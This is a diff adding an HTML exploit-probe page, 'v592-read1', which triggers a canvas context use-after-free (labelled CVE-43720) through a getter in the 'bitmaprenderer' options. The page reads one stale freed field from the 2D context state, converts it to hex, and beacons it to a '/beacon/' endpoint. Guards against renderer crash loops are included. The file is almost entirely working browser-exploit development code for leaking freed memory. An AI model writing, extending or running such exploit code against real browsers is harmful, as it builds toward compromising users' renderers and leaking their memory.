@@ -1,0 +1,188 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
+<title>V592 read1</title></head>
+<body><pre id="out">V592 — single-field read diagnostic</pre>
+<script>
+/* V592-read1: trigger the same CVE-43720 UAF as v592.html, then read
+ * exactly ONE stale context field and immediately beacon the result.
+ *
+ * Usage:
+ *   v592-read1.html?field=lw&once=1   lineWidth
+ *   v592-read1.html?field=ml&once=1   miterLimit
+ *   v592-read1.html?field=ga&once=1   globalAlpha
+ *   v592-read1.html?field=ldo&once=1  lineDashOffset
+ *   v592-read1.html?field=sb&once=1   shadowBlur
+ *
+ * once=1 stores a per-field flag in sessionStorage before the trigger.
+ * If the renderer crashes and the browser auto-reloads, the flag stops
+ * the page from triggering again and turning into a crash/OOM loop.
+ * Use once=0 (or a fresh tab) to force another run.
+ *
+ * If READ1 arrives, the read survived. If only BOOT arrives and the
+ * 4s/8s retries never fire, the renderer crashed during that read.
+ */
+var PARAM = {};
+try {
+  var qs = location.search.replace(/^\?/, '');
+  var parts = qs.split('&');
+  for (var qi = 0; qi < parts.length; qi++) {
+    if (!parts[qi]) continue;
+    var kv = parts[qi].split('=');
+    PARAM[kv[0]] = decodeURIComponent(kv[1] || '');
+  }
+} catch (e) {}
+
+var FIELD = PARAM.field || 'lw';
+var NORETRY = PARAM.noretry === '1';
+var ONCE = PARAM.once === '1';
+var O = document.getElementById('out');
+
+function storage() {
+  try { return window.sessionStorage; } catch (e) {}
+  try { return window.localStorage; } catch (e) {}
+  return null;
+}
+
+var BLOCKED = false;
+var onceKey = 'v592r_' + FIELD;
+var st = storage();
+if (st && PARAM.reset === '1') {
+  try { st.removeItem(onceKey); } catch (e) {}
+}
+if (st && ONCE) {
+  try {
+    if (st.getItem(onceKey) === '1') {
+      BLOCKED = true;
+      O.textContent = 'V592 read1 already ran for ' + FIELD +
+        ' in this tab. Close this tab and open a fresh one, or use once=0.';
+    } else {
+      st.setItem(onceKey, '1');
+    }
+  } catch (e) {}
+}
+
+function say(s) { O.textContent += '\n' + s; }
+
+function bk(tag, body) {
+  var u = '/beacon/V592R-' + tag + '?d=' + encodeURIComponent(String(body).slice(0, 800)) + '&t=' + Date.now();
+  try { new Image().src = u; } catch (e) {}
+  if (!NORETRY) {
+    setTimeout(function () { try { new Image().src = u + '&r=2'; } catch (e) {} }, 4000);
+    setTimeout(function () { try { new Image().src = u + '&r=3'; } catch (e) {} }, 8000);
+  }
+}
+
+var f64 = new Float64Array(1);
+var u32 = new Uint32Array(f64.buffer);
+var bu64 = new BigUint64Array(f64.buffer);
+function d2hex(d) {
+  f64[0] = d;
+  var hi = u32[1], lo = u32[0];
+  return '0x' + ('00000000' + hi.toString(16)).slice(-8) + ('00000000' + lo.toString(16)).slice(-8);
+}
+function d2big(d) {
+  f64[0] = d;
+  return bu64[0];
+}
+
+var STATE_SIZE = 400;
+var SAVES = 32;
+function computeCap(saveCount) {
+  var cap = 1;
+  var size = 1;
+  for (var i = 0; i < saveCount; i++) {
+    size++;
+    if (size > cap) {
+      var grow = cap + Math.floor(cap / 4) + 1;
+      cap = Math.max(size, grow);
+    }
+  }
+  return cap;
+}
+var CAP = computeCap(SAVES);
+var BUF_BYTES = CAP * STATE_SIZE;
+var LAST_IDX = SAVES;
+var LW_OFFSET = LAST_IDX * STATE_SIZE + 48;
+
+function runProbe() {
+  bk('BOOT', 'v592-read1-field=' + FIELD);
+  bk('CONFIG', 'field=' + FIELD + ',saves=' + SAVES + ',cap=' + CAP + ',buf=' + BUF_BYTES + ',lwOff=' + LW_OFFSET);
+  say('V592 read1: field=' + FIELD + ' saves=' + SAVES + ' cap=' + CAP + ' buf=' + BUF_BYTES);
+
+  var savedCtx = null;
+  var canvas = document.createElement('canvas');
+  canvas.width = 1;
+  canvas.height = 1;
+  document.body.appendChild(canvas);
+
+  var dict = {};
+  Object.defineProperty(dict, 'alpha', {
+    get: function () {
+      var ctx = canvas.getContext('2d');
+      if (!ctx) return true;
+      savedCtx = ctx;
+      ctx.lineWidth = 3.14159;
+      ctx.miterLimit = 7.77;
+      ctx.globalAlpha = 0.42;
+      ctx.lineDashOffset = 2.222;
+      ctx.shadowBlur = 5.55;
+      for (var i = 0; i < SAVES; i++) ctx.save();
+      ctx.lineWidth = 1.0;  /* realizeSaves -> external buffer allocated */
+      return true;
+    }
+  });
+
+  var bmpCtx;
+  try {
+    bmpCtx = canvas.getContext('bitmaprenderer', dict);
+  } catch (e) {
+    bk('ERR', 'bmr:' + e.name);
+  }
+
+  if (!savedCtx || !bmpCtx) {
+    bk('ERR', 'no-ctx:inner=' + !!savedCtx + ',bmr=' + !!bmpCtx);
+    say('ABORT: trigger failed');
+    return;
+  }
+
+  /* CRITICAL: exactly one read, no allocations before it. */
+  var val = null;
+  var err = null;
+  try {
+    if (FIELD === 'lw') val = savedCtx.lineWidth;
+    else if (FIELD === 'ml') val = savedCtx.miterLimit;
+    else if (FIELD === 'ga') val = savedCtx.globalAlpha;
+    else if (FIELD === 'ldo') val = savedCtx.lineDashOffset;
+    else if (FIELD === 'sb') val = savedCtx.shadowBlur;
+    else err = 'unknown-field';
+  } catch (e) {
+    err = e.name + ':' + e.message;
+  }
+
+  /* Now it is safe to allocate: report what the single read saw. */
+  if (err) {
+    bk('READ1', 'field=' + FIELD + ',ERR=' + err);
+    say('READ1: field=' + FIELD + ' ERR ' + err);
+  } else {
+    var hexv = (typeof val === 'number') ? d2hex(val) : String(val);
+    var bigv = (typeof val === 'number') ? ('0x' + d2big(val).toString(16)) : '';
+    bk('READ1', 'field=' + FIELD + ',dec=' + val + ',hex=' + hexv + ',big=' + bigv);
+    say('READ1: field=' + FIELD + ' dec=' + val + ' hex=' + hexv + ' big=' + bigv);
+  }
+
+  setTimeout(function () {
+    bk('DONE', 'v592-read1-field=' + FIELD);
+    say('\nV592 read1 complete.');
+  }, 3000);
+}
+
+if (BLOCKED) {
+  bk('BLOCKED', 'field=' + FIELD + ',once-guard');
+  say('Not running: once=1 guard is set for ' + FIELD + '.');
+  say('Open a fresh tab, or add reset=1 to force another run.');
+} else {
+  runProbe();
+}
+</script>
+</body></html>
